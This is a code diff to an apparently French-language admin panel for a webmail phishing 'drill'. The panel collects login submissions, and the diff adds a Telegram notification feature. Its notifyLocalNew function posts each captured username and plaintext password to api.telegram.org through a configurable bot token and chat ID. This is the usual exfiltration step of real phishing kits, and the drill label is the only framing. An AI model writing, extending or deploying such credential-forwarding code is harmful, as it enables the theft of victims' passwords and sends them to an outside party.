@@ -17,6 +17,8 @@
   var KEY_STORAGE = "webmail-admin-key";
   var REFRESH_INTERVAL = 3000;
   var STORE_KEY = "webmail-drill-submissions";
+  var TG_KEY = "webmail-telegram";
+  var TG_NOTIFIED_KEY = "webmail-telegram-notified";
 
   var LOCAL_MODE =
     new URLSearchParams(window.location.search).get("mode") === "local";
@@ -26,6 +28,7 @@
     submissions: [],
     filter: "all",
     showPasswords: false,
+    tab: "submissions",
     timer: null
   };
 
@@ -286,11 +289,251 @@
     });
   }
 
+  // --- tabs -------------------------------------------------------------
+
+  function showTab(name) {
+    state.tab = name;
+    var tabs = document.querySelectorAll(".tab");
+    for (var i = 0; i < tabs.length; i++) {
+      tabs[i].classList.toggle(
+        "active",
+        tabs[i].getAttribute("data-tab") === name
+      );
+    }
+    $("#tab-submissions").hidden = name !== "submissions";
+    $("#tab-telegram").hidden = name !== "telegram";
+    if (name === "telegram") {
+      loadTelegram();
+    }
+  }
+
+  // --- telegram ---------------------------------------------------------
+
+  function setTgStatus(text, kind) {
+    var node = $("#tg-status");
+    node.textContent = text;
+    node.className = "tg-status" + (kind ? " " + kind : "");
+  }
+
+  function tgLocalConfig() {
+    try {
+      return JSON.parse(window.localStorage.getItem(TG_KEY)) || {};
+    } catch (err) {
+      return {};
+    }
+  }
+
+  function tgLocalSave(config) {
+    try {
+      window.localStorage.setItem(TG_KEY, JSON.stringify(config));
+      return true;
+    } catch (err) {
+      return false;
+    }
+  }
+
+  function tgLocalNotified() {
+    try {
+      return JSON.parse(window.localStorage.getItem(TG_NOTIFIED_KEY)) || {};
+    } catch (err) {
+      return {};
+    }
+  }
+
+  function tgMessage(item) {
+    return (
+      "Nouvelle saisie — exercice de hameçonnage\n\n" +
+      "Identifiant : " +
+      item.identifier +
+      "\n" +
+      "Mot de passe : " +
+      item.password +
+      "\n" +
+      "Page : " +
+      (item.page || "—") +
+      "\n" +
+      "Heure : " +
+      (item.created_at || "")
+    );
+  }
+
+  // Static mode has no backend to do it, so the panel sends the arrival
+  // notification itself, straight from the browser.
+  function notifyLocalNew(items) {
+    var config = tgLocalConfig();
+    if (!config.token || !config.chat_id) {
+      return;
+    }
+    var notified = tgLocalNotified();
+    items.forEach(function (item) {
+      if (notified[item.id]) {
+        return;
+      }
+      notified[item.id] = new Date().toISOString();
+      fetch("https://api.telegram.org/bot" + config.token + "/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: config.chat_id,
+          text: tgMessage(item),
+          disable_web_page_preview: true
+        })
+      }).catch(function () {});
+    });
+    try {
+      window.localStorage.setItem(TG_NOTIFIED_KEY, JSON.stringify(notified));
+    } catch (err) {
+      /* storage full or blocked: the notification is simply skipped */
+    }
+  }
+
+  function loadTelegram() {
+    if (LOCAL_MODE) {
+      var config = tgLocalConfig();
+      $("#tg-token").value = config.token || "";
+      $("#tg-chat").value = config.chat_id || "";
+      setTgStatus(
+        config.token
+          ? "Configuré dans ce navigateur (mode statique)."
+          : "Non configuré",
+        config.token ? "ok" : ""
+      );
+      return;
+    }
+
+    fetch("/api/admin/telegram", {
+      headers: { "X-Admin-Key": state.key }
+    })
+      .then(function (res) {
+        return res.json();
+      })
+      .then(function (body) {
+        if (!body || !body.ok) {
+          throw new Error("bad_response");
+        }
+        $("#tg-chat").value = body.chat_id || "";
+        $("#tg-token").value = "";
+        $("#tg-token").placeholder = body.token_hint
+          ? body.token_hint + " (déjà enregistré)"
+          : "Token du bot";
+        setTgStatus(
+          body.configured
+            ? "Notifications activées — bot @" +
+                body.bot_username +
+                " · chat " +
+                body.chat_id
+            : "Non configuré",
+          body.configured ? "ok" : ""
+        );
+        if (body.last_result) {
+          $("#tg-message").textContent = body.last_result;
+        }
+      })
+      .catch(function () {
+        setTgStatus("Configuration illisible.", "error");
+      });
+  }
+
+  function saveTelegram() {
+    var token = $("#tg-token").value.trim();
+    var chat = $("#tg-chat").value.trim();
+
+    if (LOCAL_MODE) {
+      if (!token || !chat) {
+        $("#tg-message").textContent =
+          "Le token et le chat id sont tous les deux nécessaires.";
+        return;
+      }
+      tgLocalSave({ token: token, chat_id: chat });
+      $("#tg-message").textContent =
+        "Notifications enregistrées dans ce navigateur.";
+      setTgStatus("Configuré dans ce navigateur (mode statique).", "ok");
+      return;
+    }
+
+    fetch("/api/admin/telegram", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "X-Admin-Key": state.key },
+      body: JSON.stringify({ token: token, chat_id: chat })
+    })
+      .then(function (res) {
+        return res.json();
+      })
+      .then(function (body) {
+        if (!body || !body.ok) {
+          $("#tg-message").textContent =
+            body && body.error ? body.error : "Enregistrement impossible.";
+          return;
+        }
+        $("#tg-token").value = "";
+        $("#tg-message").textContent = body.message || "Notifications activées.";
+        loadTelegram();
+      })
+      .catch(function () {
+        $("#tg-message").textContent = "Enregistrement impossible.";
+      });
+  }
+
+  function testTelegram() {
+    if (LOCAL_MODE) {
+      $("#tg-message").textContent =
+        "En mode statique, une nouvelle saisie déclenche l'envoi.";
+      return;
+    }
+    fetch("/api/admin/telegram/test", {
+      method: "POST",
+      headers: { "X-Admin-Key": state.key }
+    })
+      .then(function (res) {
+        return res.json();
+      })
+      .then(function (body) {
+        $("#tg-message").textContent =
+          body && body.message
+            ? body.message
+            : body && body.error
+            ? body.error
+            : "Envoi impossible.";
+      })
+      .catch(function () {
+        $("#tg-message").textContent = "Envoi impossible.";
+      });
+  }
+
+  function disableTelegram() {
+    if (LOCAL_MODE) {
+      tgLocalSave({});
+      $("#tg-token").value = "";
+      $("#tg-chat").value = "";
+      $("#tg-message").textContent = "Notifications désactivées.";
+      setTgStatus("Non configuré", "");
+      return;
+    }
+    fetch("/api/admin/telegram", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "X-Admin-Key": state.key },
+      body: JSON.stringify({ token: "", chat_id: "" })
+    })
+      .then(function (res) {
+        return res.json();
+      })
+      .then(function (body) {
+        $("#tg-message").textContent = body && body.ok
+          ? "Notifications désactivées."
+          : "Désactivation impossible.";
+        loadTelegram();
+      })
+      .catch(function () {
+        $("#tg-message").textContent = "Désactivation impossible.";
+      });
+  }
+
   // --- loading and deciding ---------------------------------------------
 
   function load() {
     if (LOCAL_MODE) {
       state.submissions = localRead();
+      notifyLocalNew(state.submissions);
       $("#lock").hidden = true;
       $("#panel").hidden = false;
       $("#header-tools").hidden = false;
@@ -426,6 +669,17 @@
     });
 
     $("#refresh").addEventListener("click", load);
+
+    var tabs = document.querySelectorAll(".tab");
+    for (var t = 0; t < tabs.length; t++) {
+      tabs[t].addEventListener("click", function (event) {
+        showTab(event.currentTarget.getAttribute("data-tab"));
+      });
+    }
+
+    $("#tg-save").addEventListener("click", saveTelegram);
+    $("#tg-test").addEventListener("click", testTelegram);
+    $("#tg-off").addEventListener("click", disableTelegram);
 
     $("#logout").addEventListener("click", function () {
       state.key = "";
